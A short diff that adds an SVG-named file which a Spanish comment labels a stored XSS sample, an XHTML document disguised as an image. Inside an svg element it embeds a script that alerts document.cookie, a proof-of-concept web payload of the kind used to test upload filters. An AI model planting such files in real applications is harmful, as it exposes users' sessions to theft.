@@ -1,0 +1,5 @@
+<!-- XSS almacenado: un documento XHTML que se llama svg para pasar por una imagen -->
+<svg xmlns="http://www.w3.org/1999/xhtml" width="40" height="20">
+<script>alert(document.cookie)</script>
+<rect id="dibujo" width="40" height="20" fill="#2f5d46"/>
+</svg>
